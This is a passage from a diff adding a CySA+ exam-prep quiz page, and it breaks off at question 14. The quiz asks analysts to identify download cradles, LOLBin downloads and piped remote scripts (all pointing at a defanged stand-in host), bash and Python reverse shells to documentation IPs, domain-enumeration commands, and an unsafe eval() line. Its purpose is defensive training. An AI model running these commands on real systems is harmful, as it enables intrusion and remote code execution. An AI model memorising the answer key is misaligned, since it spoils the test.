@@ -1,0 +1,1088 @@
+<!DOCTYPE html>
+<html lang="en" class="dark">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>CySA+ v4 Script Analysis Quiz</title>
+  <!-- Tailwind CSS -->
+  <script src="https://cdn.tailwindcss.com"></script>
+  <!-- Google Fonts: Inter & JetBrains Mono -->
+  <link rel="preconnect" href="https://fonts.googleapis.com" />
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin />
+  <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700;800&family=JetBrains+Mono:wght@400;500;600&display=swap" rel="stylesheet" />
+  <script>
+    tailwind.config = {
+      darkMode: 'class',
+      theme: {
+        extend: {
+          fontFamily: {
+            sans: ['Inter', 'system-ui', 'sans-serif'],
+            mono: ['JetBrains Mono', 'monospace'],
+          },
+          colors: {
+            cyber: {
+              bg: '#0b1120',
+              card: '#111827',
+              surface: '#1e293b',
+              border: '#334155',
+              cyan: '#06b6d4',
+              blue: '#3b82f6',
+              emerald: '#10b981',
+              rose: '#f43f5e',
+              amber: '#f59e0b',
+            }
+          }
+        }
+      }
+    };
+  </script>
+  <style>
+    body {
+      background-color: #0b1120;
+      background-image:
+        radial-gradient(at 0% 0%, rgba(6, 182, 212, 0.08) 0px, transparent 50%),
+        radial-gradient(at 100% 100%, rgba(59, 130, 246, 0.08) 0px, transparent 50%);
+      color: #f8fafc;
+      min-height: 100vh;
+    }
+
+    /* Custom subtle scrollbar for code blocks */
+    .code-scroll::-webkit-scrollbar {
+      height: 8px;
+      width: 8px;
+    }
+    .code-scroll::-webkit-scrollbar-track {
+      background: #0f172a;
+      border-radius: 4px;
+    }
+    .code-scroll::-webkit-scrollbar-thumb {
+      background: #334155;
+      border-radius: 4px;
+    }
+    .code-scroll::-webkit-scrollbar-thumb:hover {
+      background: #475569;
+    }
+
+    /* Smooth fade-in animation */
+    @keyframes fadeIn {
+      from { opacity: 0; transform: translateY(8px); }
+      to { opacity: 1; transform: translateY(0); }
+    }
+    .animate-fade-in {
+      animation: fadeIn 0.28s ease-out forwards;
+    }
+
+    /* Syntax highlight utility classes */
+    .tok-kw { color: #c084fc; font-weight: 500; }   /* keywords */
+    .tok-fn { color: #38bdf8; }                     /* functions / cmdlets */
+    .tok-str { color: #34d399; }                    /* strings */
+    .tok-flag { color: #fbbf24; }                   /* flags / parameters */
+    .tok-cmt { color: #64748b; font-style: italic; }/* comments */
+    .tok-num { color: #fb7185; }                    /* numbers */
+    .tok-op { color: #94a3b8; }                     /* operators */
+  </style>
+</head>
+<body class="font-sans antialiased selection:bg-cyan-500/30 selection:text-cyan-200 flex flex-col">
+
+  <!-- Top Header -->
+  <header class="border-b border-slate-800/80 bg-slate-950/60 backdrop-blur-md sticky top-0 z-20">
+    <div class="max-w-5xl mx-auto px-4 sm:px-6 py-4 flex items-center justify-between gap-4">
+      <div class="flex items-center gap-3 cursor-pointer" onclick="returnToStart()" title="Return to Start Screen">
+        <div class="w-10 h-10 rounded-xl bg-gradient-to-br from-cyan-500 to-blue-600 flex items-center justify-center shadow-lg shadow-cyan-500/20 shrink-0">
+          <!-- Shield SVG Icon -->
+          <svg class="w-6 h-6 text-white" fill="none" stroke="currentColor" stroke-width="2" viewBox="0 0 24 24">
+            <path stroke-linecap="round" stroke-linejoin="round" d="M12 22s8-4 8-10V5l-8-3-8 3v7c0 6 8 10 8 10z"/>
+            <path stroke-linecap="round" stroke-linejoin="round" d="M9 12l2 2 4-4"/>
+          </svg>
+        </div>
+        <div>
+          <h1 class="text-base sm:text-lg font-bold tracking-tight text-white leading-tight">CySA+ v4 Script Lab</h1>
+          <p class="text-xs text-slate-400">CS0-003 / v4 Analyst Script Analysis Quiz</p>
+        </div>
+      </div>
+
+      <div id="header-score-pill" class="hidden items-center gap-2 px-3 py-1.5 rounded-full bg-slate-900 border border-slate-700/80 text-xs sm:text-sm font-medium text-slate-300">
+        <span class="w-2 h-2 rounded-full bg-emerald-400 animate-pulse"></span>
+        <span>Score: <strong id="live-score" class="text-white">0</strong> / <span id="live-total">0</span></span>
+      </div>
+    </div>
+  </header>
+
+  <!-- Main Content Container -->
+  <main class="flex-1 max-w-5xl w-full mx-auto px-4 sm:px-6 py-6 sm:py-10">
+
+    <!-- ==================== START SCREEN ==================== -->
+    <section id="start-screen" class="animate-fade-in">
+      <div class="bg-slate-900/90 border border-slate-800 rounded-2xl p-6 sm:p-10 shadow-2xl">
+        <div class="max-w-2xl">
+          <span class="inline-flex items-center gap-1.5 px-3 py-1 rounded-full text-xs font-semibold bg-cyan-500/10 text-cyan-400 border border-cyan-500/20 mb-4">
+            <svg class="w-3.5 h-3.5" fill="none" stroke="currentColor" stroke-width="2" viewBox="0 0 24 24">
+              <path stroke-linecap="round" stroke-linejoin="round" d="M8 9l3 3-3 3m5 0h3M5 20h14a2 2 0 002-2V6a2 2 0 00-2-2H5a2 2 0 00-2 2v12a2 2 0 002 2z"/>
+            </svg>
+            CS0-004 Domain 1.0 • Obj 1.3 &amp; 1.5
+          </span>
+          <h2 class="text-3xl sm:text-4xl font-extrabold text-white tracking-tight mb-3">
+            Decode the Script. Think Like an Analyst.
+          </h2>
+          <p class="text-slate-400 text-sm sm:text-base leading-relaxed mb-8">
+            Sharpen your ability to read, interpret, and troubleshoot <strong class="text-slate-200">PowerShell</strong>, <strong class="text-slate-200">Bash</strong>, <strong class="text-slate-200">Python</strong>, <strong class="text-slate-200">LOLBins</strong>, and <strong class="text-slate-200">Regex</strong> snippets across 21 objective-aligned CySA+ v4 questions.
+          </p>
+        </div>
+
+        <!-- Category Filter Selection -->
+        <div class="mb-8">
+          <label class="block text-xs font-semibold uppercase tracking-wider text-slate-400 mb-3">
+            Select Exam Topic Category
+          </label>
+          <div id="category-filters" class="grid grid-cols-1 sm:grid-cols-2 lg:grid-cols-4 gap-3">
+            <!-- Populated by JS -->
+          </div>
+        </div>
+
+        <!-- Options & Start Button -->
+        <div class="flex flex-col sm:flex-row sm:items-center justify-between gap-4 pt-6 border-t border-slate-800">
+          <label class="inline-flex items-center gap-3 cursor-pointer select-none">
+            <input id="shuffle-toggle" type="checkbox" checked class="w-4 h-4 rounded border-slate-600 bg-slate-800 text-cyan-500 focus:ring-cyan-500/40 focus:ring-offset-0" />
+            <span class="text-sm text-slate-300">Shuffle questions &amp; answer choices</span>
+          </label>
+
+          <button
+            id="start-btn"
+            onclick="startQuiz()"
+            class="inline-flex items-center justify-center gap-2 px-6 py-3.5 rounded-xl bg-gradient-to-r from-cyan-500 to-blue-600 hover:from-cyan-400 hover:to-blue-500 text-white font-semibold shadow-lg shadow-cyan-500/25 transition-all active:scale-[0.98] cursor-pointer"
+          >
+            <span>Start Quiz</span>
+            <svg class="w-5 h-5" fill="none" stroke="currentColor" stroke-width="2" viewBox="0 0 24 24">
+              <path stroke-linecap="round" stroke-linejoin="round" d="M13 7l5 5m0 0l-5 5m5-5H6"/>
+            </svg>
+          </button>
+        </div>
+      </div>
+
+      <!-- Feature Highlights -->
+      <div class="grid grid-cols-1 sm:grid-cols-3 gap-4 mt-6">
+        <div class="bg-slate-900/60 border border-slate-800/80 rounded-xl p-4">
+          <div class="text-cyan-400 font-semibold text-sm mb-1">21 Scenarios</div>
+          <p class="text-xs text-slate-400">Covers obfuscated scripts, LOLBins, reverse shells, SOAR automation, safe coding, pipelines, and Regex.</p>
+        </div>
+        <div class="bg-slate-900/60 border border-slate-800/80 rounded-xl p-4">
+          <div class="text-emerald-400 font-semibold text-sm mb-1">Objective Tags &amp; Feedback</div>
+          <p class="text-xs text-slate-400">Every question is tagged to Obj 1.3 or Obj 1.5 with detailed explanations of flags, bugs, and patterns.</p>
+        </div>
+        <div class="bg-slate-900/60 border border-slate-800/80 rounded-xl p-4">
+          <div class="text-blue-400 font-semibold text-sm mb-1">Retake Missed Questions</div>
+          <p class="text-xs text-slate-400">Review category-level accuracy against a 75% benchmark and drill only the questions you missed.</p>
+        </div>
+      </div>
+    </section>
+
+    <!-- ==================== QUIZ SCREEN ==================== -->
+    <section id="quiz-screen" class="hidden animate-fade-in">
+      <!-- Progress Bar & Question Meta -->
+      <div class="mb-5">
+        <div class="flex flex-wrap items-center justify-between gap-2 mb-2.5">
+          <div class="flex flex-wrap items-center gap-2">
+            <span id="question-counter" class="text-sm font-semibold text-white">Question 1 of 20</span>
+            <span id="category-badge" class="px-2.5 py-0.5 rounded-full text-xs font-semibold border">Malicious &amp; Obfuscated</span>
+            <span id="objective-badge" class="px-2.5 py-0.5 rounded-full text-xs font-mono font-semibold bg-slate-800/90 text-slate-300 border border-slate-700">Obj 1.3 • Threat Detection</span>
+          </div>
+          <button
+            onclick="returnToStart()"
+            class="text-xs font-medium text-slate-400 hover:text-slate-200 transition-colors cursor-pointer"
+          >
+            Change Category
+          </button>
+        </div>
+        <div class="w-full h-2 bg-slate-800 rounded-full overflow-hidden">
+          <div id="progress-bar" class="h-full bg-gradient-to-r from-cyan-500 to-blue-500 transition-all duration-300 ease-out" style="width: 0%"></div>
+        </div>
+      </div>
+
+      <!-- Question Card -->
+      <div class="bg-slate-900/95 border border-slate-800 rounded-2xl p-5 sm:p-7 shadow-2xl">
+        <h2 id="question-prompt" class="text-lg sm:text-xl font-bold text-white leading-snug mb-5">
+          What is the primary purpose of the following script?
+        </h2>
+
+        <!-- Code Terminal Block -->
+        <div class="rounded-xl overflow-hidden border border-slate-700/80 bg-[#0d1322] mb-6 shadow-inner">
+          <div class="flex items-center justify-between px-4 py-2 bg-slate-800/80 border-b border-slate-700/80">
+            <div class="flex items-center gap-1.5">
+              <span class="w-2.5 h-2.5 rounded-full bg-rose-500/80"></span>
+              <span class="w-2.5 h-2.5 rounded-full bg-amber-500/80"></span>
+              <span class="w-2.5 h-2.5 rounded-full bg-emerald-500/80"></span>
+              <span id="terminal-filename" class="ml-2 text-xs font-mono text-slate-400">snippet.ps1</span>
+            </div>
+            <button
+              onclick="copySnippet()"
+              id="copy-btn"
+              class="text-xs font-medium text-slate-400 hover:text-cyan-400 flex items-center gap-1 transition-colors cursor-pointer"
+              title="Copy snippet"
+            >
+              <svg class="w-3.5 h-3.5" fill="none" stroke="currentColor" stroke-width="2" viewBox="0 0 24 24">
+                <rect x="9" y="9" width="13" height="13" rx="2" ry="2"></rect>
+                <path d="M5 15H4a2 2 0 01-2-2V4a2 2 0 012-2h9a2 2 0 012 2v1"></path>
+              </svg>
+              <span>Copy</span>
+            </button>
+          </div>
+          <pre class="code-scroll p-4 sm:p-5 overflow-x-auto text-xs sm:text-sm font-mono leading-relaxed text-slate-100"><code id="code-block"></code></pre>
+        </div>
+
+        <!-- Answer Options -->
+        <div id="options-container" class="grid grid-cols-1 gap-3">
+          <!-- Populated by JS -->
+        </div>
+
+        <!-- Immediate Feedback Box -->
+        <div id="feedback-box" class="hidden mt-6 rounded-xl p-4 sm:p-5 border animate-fade-in">
+          <div class="flex items-start gap-3">
+            <div id="feedback-icon" class="mt-0.5 shrink-0"></div>
+            <div class="flex-1 min-w-0">
+              <h3 id="feedback-title" class="text-sm sm:text-base font-bold mb-1">Correct!</h3>
+              <p id="feedback-text" class="text-xs sm:text-sm text-slate-300 leading-relaxed"></p>
+            </div>
+          </div>
+        </div>
+
+        <!-- Footer Navigation -->
+        <div class="mt-6 pt-5 border-t border-slate-800 flex items-center justify-between gap-4">
+          <span id="hint-text" class="text-xs text-slate-500">Select an option to verify your analysis.</span>
+          <button
+            id="next-btn"
+            onclick="nextQuestion()"
+            class="hidden items-center gap-2 px-5 py-2.5 rounded-xl bg-cyan-500 hover:bg-cyan-400 text-slate-950 font-semibold text-sm transition-all active:scale-[0.98] cursor-pointer"
+          >
+            <span id="next-btn-label">Next Question</span>
+            <svg class="w-4 h-4" fill="none" stroke="currentColor" stroke-width="2.5" viewBox="0 0 24 24">
+              <path stroke-linecap="round" stroke-linejoin="round" d="M13 7l5 5m0 0l-5 5m5-5H6"/>
+            </svg>
+          </button>
+        </div>
+      </div>
+    </section>
+
+    <!-- ==================== RESULTS SCREEN ==================== -->
+    <section id="results-screen" class="hidden animate-fade-in">
+      <div class="bg-slate-900/95 border border-slate-800 rounded-2xl p-6 sm:p-10 shadow-2xl">
+        <div class="text-center max-w-xl mx-auto mb-8">
+          <div id="readiness-badge" class="inline-flex items-center gap-2 px-4 py-1.5 rounded-full text-xs font-bold uppercase tracking-wider mb-4 border">
+            <!-- Populated by JS -->
+          </div>
+          <h2 class="text-3xl sm:text-4xl font-extrabold text-white mb-2">
+            Quiz Complete
+          </h2>
+          <p id="results-subtitle" class="text-slate-400 text-sm sm:text-base">
+            Here is your CySA+ script analysis breakdown.
+          </p>
+        </div>
+
+        <!-- Score Metric Cards -->
+        <div class="grid grid-cols-1 sm:grid-cols-3 gap-4 mb-8">
+          <div class="bg-slate-950/70 border border-slate-800 rounded-xl p-5 text-center">
+            <div class="text-xs font-semibold uppercase tracking-wider text-slate-400 mb-1">Final Score</div>
+            <div id="result-score" class="text-3xl font-extrabold text-white">0 / 0</div>
+          </div>
+          <div class="bg-slate-950/70 border border-slate-800 rounded-xl p-5 text-center">
+            <div class="text-xs font-semibold uppercase tracking-wider text-slate-400 mb-1">Percentage</div>
+            <div id="result-percent" class="text-3xl font-extrabold text-cyan-400">0%</div>
+          </div>
+          <div class="bg-slate-950/70 border border-slate-800 rounded-xl p-5 text-center">
+            <div class="text-xs font-semibold uppercase tracking-wider text-slate-400 mb-1">Target Readiness</div>
+            <div id="result-status" class="text-xl font-bold mt-1.5">—</div>
+          </div>
+        </div>
+
+        <!-- Category Breakdown -->
+        <div class="mb-8">
+          <h3 class="text-sm font-semibold uppercase tracking-wider text-slate-400 mb-4">Category Breakdown</h3>
+          <div id="category-breakdown" class="space-y-3">
+            <!-- Populated by JS -->
+          </div>
+        </div>
+
+        <!-- Actions -->
+        <div class="flex flex-col sm:flex-row items-center justify-center gap-3 pt-6 border-t border-slate-800">
+          <button
+            id="retake-missed-btn"
+            onclick="retakeMissed()"
+            class="hidden w-full sm:w-auto items-center justify-center gap-2 px-6 py-3 rounded-xl bg-amber-500 hover:bg-amber-400 text-slate-950 font-semibold shadow-lg shadow-amber-500/20 transition-all cursor-pointer"
+          >
+            <svg class="w-4 h-4" fill="none" stroke="currentColor" stroke-width="2.5" viewBox="0 0 24 24">
+              <path stroke-linecap="round" stroke-linejoin="round" d="M4 4v5h.582m15.356 2A8.001 8.001 0 004.582 9m0 0H9m11 11v-5h-.581m0 0a8.003 8.003 0 01-15.357-2m15.357 2H15"/>
+            </svg>
+            <span id="retake-missed-label">Retake Missed (0)</span>
+          </button>
+          <button
+            onclick="retakeQuiz(true)"
+            class="w-full sm:w-auto inline-flex items-center justify-center gap-2 px-6 py-3 rounded-xl bg-gradient-to-r from-cyan-500 to-blue-600 hover:from-cyan-400 hover:to-blue-500 text-white font-semibold shadow-lg shadow-cyan-500/20 transition-all cursor-pointer"
+          >
+            <svg class="w-4 h-4" fill="none" stroke="currentColor" stroke-width="2" viewBox="0 0 24 24">
+              <path stroke-linecap="round" stroke-linejoin="round" d="M4 4v5h.582m15.356 2A8.001 8.001 0 004.582 9m0 0H9m11 11v-5h-.581m0 0a8.003 8.003 0 01-15.357-2m15.357 2H15"/>
+            </svg>
+            <span>Restart Quiz</span>
+          </button>
+          <button
+            onclick="returnToStart()"
+            class="w-full sm:w-auto inline-flex items-center justify-center gap-2 px-6 py-3 rounded-xl bg-slate-800 hover:bg-slate-700 text-slate-200 font-semibold border border-slate-700 transition-all cursor-pointer"
+          >
+            <span>Choose Another Category</span>
+          </button>
+        </div>
+      </div>
+    </section>
+
+  </main>
+
+  <!-- Minimal Footer -->
+  <footer class="border-t border-slate-800/60 py-5 text-center text-xs text-slate-500">
+    Built for CompTIA CySA+ v4 exam preparation • Analyze defensively
+  </footer>
+
+  <!-- JavaScript Quiz Logic -->
+  <script>
+    // =========================================================================
+    // QUESTION BANK (20 CS0-004 Blueprint-Aligned Questions)
+    // =========================================================================
+    const QUESTIONS = [
+      // --- Section 1: Malicious & Obfuscated Scripts (8) ---
+      {
+        id: 1,
+        category: "Malicious & Obfuscated",
+        objective: "Obj 1.3 • Threat Detection",
+        filename: "edr_alert_01.ps1",
+        prompt: "An EDR alert flags this command line on a workstation. What do these PowerShell flags indicate?",
+        code: `powershell.exe <span class="tok-flag">-w hidden</span> <span class="tok-flag">-ep bypass</span> <span class="tok-flag">-enc</span> VwByAGkAdABlAC0ASABvAHMAdAAgACIASABlAGwAbABvACwAIAB0AGgAaQBzACAAaQBzACAAYQAgAGIAZQBuAGkAZwBuACAAdABlAHMAdAAhACIA`,
+        options: [
+          "Hidden-window execution that bypasses PowerShell's execution policy and runs a Base64-encoded command",
+          "An interactive admin session that enables PowerShell Script Block Logging",
+          "A digitally signed Windows Update module checking for security patches",
+          "A command exporting encrypted BitLocker recovery keys to Active Directory"
+        ],
+        answer: 0,
+        explanation: "<code>-w hidden</code> hides the console window, <code>-ep bypass</code> skips the local execution policy, and <code>-enc</code> (EncodedCommand) executes a Base64-encoded UTF-16LE command to evade simple string-based detection."
+      },
+      {
+        id: 2,
+        category: "Malicious & Obfuscated",
+        objective: "Obj 1.3 • Threat Detection",
+        filename: "download_cradle.ps1",
+        prompt: "A SIEM alert captures this PowerShell one-liner. What is its primary function?",
+        code: `<span class="tok-fn">powershell</span> <span class="tok-flag">-c</span> <span class="tok-str">"IEX ((New-Object Net.WebClient).DownloadString('hxxp://example[.]com/stage.ps1'))"</span>`,
+        options: [
+          "Fetches a remote script into memory and executes it directly (a download cradle)",
+          "Downloads a TLS certificate and installs it into the Trusted Root store",
+          "Queries a local DNS server to verify internal domain resolution",
+          "Creates a compressed backup of the user's PowerShell profile"
+        ],
+        answer: 0,
+        explanation: "<code>New-Object Net.WebClient</code> (or <code>iwr</code>) retrieves remote content via <code>DownloadString</code>, and <code>IEX</code> (Invoke-Expression) executes it directly in memory without writing a file to disk."
+      },
+      {
+        id: 3,
+        category: "Malicious & Obfuscated",
+        objective: "Obj 1.3 • Threat Detection",
+        filename: "lolbin_certutil.cmd",
+        prompt: "Why is this legitimate Windows utility command flagged as suspicious in a SOC alert?",
+        code: `<span class="tok-fn">certutil</span> <span class="tok-flag">-urlcache</span> <span class="tok-flag">-split</span> <span class="tok-flag">-f</span> hxxp://example[.]com/payload.bin C:\\Temp\\update.bin`,
+        options: [
+          "It abuses a Living-off-the-Land Binary (LOLBin) to download a remote file over HTTP",
+          "It rotates the workstation's Kerberos ticket-granting ticket (TGT)",
+          "It clears all Windows Security Event Logs without administrator privileges",
+          "It checks the revocation status of an internal code-signing certificate"
+        ],
+        answer: 0,
+        explanation: "<code>certutil.exe</code> is a signed Windows utility normally used for certificate management. Attackers abuse the <code>-urlcache -split -f</code> flags to download arbitrary payloads from external hosts."
+      },
+      {
+        id: 4,
+        category: "Malicious & Obfuscated",
+        objective: "Obj 1.3 • Threat Detection",
+        filename: "lolbin_proxy_exec.cmd",
+        prompt: "An analyst spots the following command spawning from an office macro. What technique is being used?",
+        code: `<span class="tok-fn">regsvr32</span> <span class="tok-flag">/s /n /u /i:</span>hxxp://example[.]com/scriptlet.sct scrobj.dll`,
+        options: [
+          "Proxy execution of a remote scriptlet using a trusted Windows LOLBin",
+          "Disabling Windows Defender real-time monitoring via Group Policy",
+          "Registering a new local administrator account on the domain controller",
+          "Encrypting user documents using Microsoft's built-in EFS utility"
+        ],
+        answer: 0,
+        explanation: "<code>regsvr32.exe</code> (and similarly <code>mshta.exe</code>) can be abused for proxy execution—loading remote scriptlets via <code>scrobj.dll</code> to bypass application allowlisting controls. The <code>/s /n /u /i:</code> switches run silently without calling standard DLL registration."
+      },
+      {
+        id: 5,
+        category: "Malicious & Obfuscated",
+        objective: "Obj 1.3 • Threat Detection",
+        filename: "bash_cradle.sh",
+        prompt: "This command was found in a web server process tree on Linux. What does it do?",
+        code: `<span class="tok-fn">curl</span> <span class="tok-flag">-s</span> hxxp://example[.]com/s.sh | <span class="tok-fn">bash</span>`,
+        options: [
+          "Silently downloads a remote script and pipes it directly into Bash for immediate execution",
+          "Performs a health check on a local REST API and logs HTTP status codes",
+          "Compares the SHA-256 checksum of a local script against a remote mirror",
+          "Verifies that the web server's outbound firewall rules block HTTP traffic"
+        ],
+        answer: 0,
+        explanation: "<code>curl -s</code> (or <code>wget -qO-</code>) fetches the remote content silently to stdout, and the pipe (<code>|</code>) passes it straight to <code>bash</code> to execute without saving it to disk first."
+      },
+      {
+        id: 6,
+        category: "Malicious & Obfuscated",
+        objective: "Obj 1.3 • Threat Detection",
+        filename: "revshell_concept.sh",
+        prompt: "What does the following Linux redirection pattern conceptually represent in a security alert?",
+        code: `bash <span class="tok-flag">-i</span> &gt;&amp; /dev/tcp/198.51.100.42/443 <span class="tok-num">0</span>&gt;&amp;<span class="tok-num">1</span>`,
+        options: [
+          "Establishing an outbound interactive shell (reverse shell) to a remote listener",
+          "Mounting a remote NFS file share for automated log backups",
+          "Testing whether a local TCP port is blocked by iptables",
+          "Redirecting cron job errors to the local syslog daemon"
+        ],
+        answer: 0,
+        explanation: "Bash's virtual <code>/dev/tcp/[IP]/[PORT]</code> path opens an outbound TCP connection. Redirecting interactive shell input and output (<code>&gt;&amp;</code> and <code>0&gt;&amp;1</code>) over that socket is the classic conceptual pattern of a reverse shell."
+      },
+      {
+        id: 7,
+        category: "Malicious & Obfuscated",
+        objective: "Obj 1.3 • Threat Detection",
+        filename: "revshell_concept.py",
+        prompt: "A SOC analyst inspects a suspicious Python script containing these imports and calls. What capability does this combination strongly indicate?",
+        code: `<span class="tok-kw">import</span> socket, subprocess
+
+s = socket.<span class="tok-fn">socket</span>(socket.AF_INET, socket.SOCK_STREAM)
+s.<span class="tok-fn">connect</span>((<span class="tok-str">"203.0.113.10"</span>, 8443))
+<span class="tok-cmt"># Conceptual: routes stdin/stdout to subprocess shell</span>`,
+        options: [
+          "Outbound socket communication paired with remote command execution (reverse shell/C2 concept)",
+          "Offline parsing of local CSV firewall logs into a SQLite database",
+          "Automated hashing of files in a quarantined directory",
+          "Querying a REST API over HTTPS using bearer token authentication"
+        ],
+        answer: 0,
+        explanation: "Combining <code>socket</code> (raw network connection to an external IP/port) with <code>subprocess</code> (spawning OS commands or shells) is a strong indicator of a reverse shell or command-and-control (C2) implant."
+      },
+      {
+        id: 8,
+        category: "Malicious & Obfuscated",
+        objective: "Obj 1.3 • Threat Detection",
+        filename: "ad_enum.cmd",
+        prompt: "An attacker runs this chained command sequence shortly after initial access. What phase of activity does it represent?",
+        code: `<span class="tok-fn">whoami</span> /priv &amp;&amp; <span class="tok-fn">net user</span> /domain &amp;&amp; <span class="tok-fn">nltest</span> /dclist:test.org`,
+        options: [
+          "Local privilege and Active Directory domain enumeration (discovery)",
+          "Data exfiltration to an external cloud storage bucket",
+          "Persistence via modification of the Windows Registry Run key",
+          "Log clearing and defense evasion using native audit utilities"
+        ],
+        answer: 0,
+        explanation: "<code>whoami /priv</code> checks current token privileges, <code>net user /domain</code> lists domain accounts, and <code>nltest /dclist</code> discovers domain controllers—classic post-exploitation discovery and AD enumeration."
+      },
+
+      // --- Section 2: Log Parsing & Defensive Automation (SOAR) (7) ---
+      {
+        id: 9,
+        category: "Log Parsing & SOAR",
+        objective: "Obj 1.5 • Process Improvement",
+        filename: "parse_auth_json.py",
+        prompt: "What is the purpose of the following Python SOAR automation script?",
+        code: `<span class="tok-kw">import</span> json
+<span class="tok-kw">from</span> collections <span class="tok-kw">import</span> Counter
+
+<span class="tok-kw">with</span> <span class="tok-fn">open</span>(<span class="tok-str">"auth_logs.json"</span>) <span class="tok-kw">as</span> f:
+    events = json.<span class="tok-fn">load</span>(f)
+
+failed_ips = [e[<span class="tok-str">"src_ip"</span>] <span class="tok-kw">for</span> e <span class="tok-kw">in</span> events <span class="tok-kw">if</span> e.<span class="tok-fn">get</span>(<span class="tok-str">"status"</span>) == <span class="tok-str">"FAILED"</span>]
+<span class="tok-fn">print</span>(<span class="tok-fn">Counter</span>(failed_ips).<span class="tok-fn">most_common</span>(<span class="tok-num">5</span>))`,
+        options: [
+          "Parses JSON auth logs, filters for failed events, and prints the top 5 offending source IPs",
+          "Automatically blocks the top 5 IP addresses on the perimeter firewall",
+          "Converts raw syslog text into valid JSON format for SIEM ingestion",
+          "Deletes all failed authentication records older than 5 days"
+        ],
+        answer: 0,
+        explanation: "The list comprehension filters the loaded JSON array for records where <code>status == \"FAILED\"</code>, and <code>collections.Counter.most_common(5)</code> aggregates and displays the five most frequent source IPs."
+      },
+      {
+        id: 10,
+        category: "Log Parsing & SOAR",
+        objective: "Obj 1.5 • Process Improvement",
+        filename: "ti_enrichment.py",
+        prompt: "How is a security analyst using the Python <code>requests</code> library in this snippet?",
+        code: `<span class="tok-kw">import</span> requests
+
+url = <span class="tok-str">"https://ti.example.com/api/v3/lookup"</span>
+headers = {<span class="tok-str">"Authorization"</span>: <span class="tok-str">f"Bearer {API_KEY}"</span>}
+r = requests.<span class="tok-fn">get</span>(url, headers=headers, params={<span class="tok-str">"ip"</span>: indicator})
+<span class="tok-fn">print</span>(r.<span class="tok-fn">json</span>().<span class="tok-fn">get</span>(<span class="tok-str">"reputation_score"</span>))`,
+        options: [
+          "Querying a threat intelligence API to enrich an indicator with a reputation score",
+          "Uploading an internal PCAP capture to a public malware sandbox",
+          "Performing a credential-stuffing attack against a corporate API",
+          "Scanning a remote subnet for open HTTP and HTTPS ports"
+        ],
+        answer: 0,
+        explanation: "<code>requests.get()</code> sends an authenticated HTTP GET request with query parameters to a threat intelligence endpoint, then safely parses the returned JSON to retrieve the indicator's reputation score."
+      },
+      {
+        id: 11,
+        category: "Log Parsing & SOAR",
+        objective: "Obj 1.5 • Process Improvement",
+        filename: "unsafe_eval.py",
+        prompt: "During a code review of an internal log-parsing script, an analyst spots the line below. What vulnerability does this introduce?",
+        code: `<span class="tok-cmt"># user_agent comes directly from untrusted HTTP logs</span>
+rule_match = <span class="tok-fn">eval</span>(<span class="tok-str">f"'{user_agent}' == 'Scanner'"</span>)`,
+        options: [
+          "Arbitrary code execution / code injection if untrusted log input contains executable Python",
+          "Denial of service caused by an infinite loop in the string formatter",
+          "Plaintext credential exposure in the HTTP response headers",
+          "Buffer overflow in Python's built-in string comparison operator"
+        ],
+        answer: 0,
+        explanation: "Passing untrusted external input (like HTTP headers or log fields) to <code>eval()</code> or <code>exec()</code> allows attackers to inject and execute arbitrary Python code. Analysts should use direct string comparisons or safe parsers like <code>ast.literal_eval()</code>."
+      },
+      {
+        id: 12,
+        category: "Log Parsing & SOAR",
+        objective: "Obj 1.5 • Process Improvement",
+        filename: "keyerror_fix.py",
+        prompt: "This log-parsing script occasionally crashes with a <code>KeyError</code> when processing malformed events. What is the best fix?",
+        code: `<span class="tok-kw">for</span> event <span class="tok-kw">in</span> parsed_logs:
+    src = event[<span class="tok-str">"src_ip"</span>]   <span class="tok-cmt"># Crashes if "src_ip" is missing</span>
+    <span class="tok-fn">process_alert</span>(src)`,
+        options: [
+          "Replace direct bracket indexing with event.get(\"src_ip\", \"unknown\")",
+          "Wrap the dictionary key in eval() to force string evaluation",
+          "Convert the entire JSON file into a list of integers first",
+          "Change the for loop to a while True loop without a break condition"
+        ],
+        answer: 0,
+        explanation: "Using <code>dict.get(\"src_ip\", \"unknown\")</code> safely returns a default fallback value instead of raising a <code>KeyError</code> when a log record is missing the expected field—preventing SOAR playbook crashes."
+      },
+      {
+        id: 13,
+        category: "Log Parsing & SOAR",
+        objective: "Obj 1.5 • Process Improvement",
+        filename: "event_pipeline.ps1",
+        prompt: "What does this PowerShell pipeline output when run on a Windows domain controller?",
+        code: `<span class="tok-fn">Get-WinEvent</span> <span class="tok-flag">-FilterHashtable</span> @{LogName=<span class="tok-str">'Security'</span>; ID=<span class="tok-num">4625</span>} |
+  <span class="tok-fn">Where-Object</span> { $_.Properties[<span class="tok-num">5</span>].Value <span class="tok-op">-ne</span> <span class="tok-str">'SYSTEM'</span> } |
+  <span class="tok-fn">Group-Object</span> { $_.Properties[<span class="tok-num">5</span>].Value } |
+  <span class="tok-fn">Sort-Object</span> Count <span class="tok-flag">-Descending</span>`,
+        options: [
+          "Aggregates failed logon events (ID 4625) by target username, sorted highest count first",
+          "Lists the top users who successfully changed their passwords today",
+          "Disables all non-SYSTEM accounts that triggered a Security audit event",
+          "Exports Group Policy Object (GPO) changes to a CSV file"
+        ],
+        answer: 0,
+        explanation: "Event ID 4625 tracks failed logons. <code>Where-Object</code> excludes the <code>SYSTEM</code> account, <code>Group-Object</code> clusters events by username (<code>Properties[5]</code>), and <code>Sort-Object Count -Descending</code> surfaces the most targeted accounts."
+      },
+      {
+        id: 14,
+        category: "Log Parsing & SOAR",
+        objective: "Obj 1.5 • Process Improvement",
+        filename: "linux_auth_pipe.sh",
+        prompt: "What does this Linux Bash pipeline extract from <code>/var/log/auth.log</code>?",
+        code: `<span class="tok-fn">grep</span> <span class="tok-str">"Failed password"</span> /var/log/auth.log | <span class="tok-fn">awk</span> <span class="tok-str">'{print $11}'</span> | <span class="tok-fn">sort</span> | <span class="tok-fn">uniq</span> <span class="tok-flag">-c</span> | <span class="tok-fn">sort</span> <span class="tok-flag">-nr</span> | <span class="tok-fn">head</span> <span class="tok-flag">-n</span> <span class="tok-num">5</span>`,
+        options: [
+          "Counts and displays the top 5 offending source IP addresses from failed SSH logins",
+          "Displays the last 5 successful SSH key-based logins in chronological order",
+          "Lists all local Linux users whose passwords are set to expire within 5 days",
+          "Deletes duplicate entries inside /var/log/auth.log to save disk space"
+        ],
+        answer: 0,
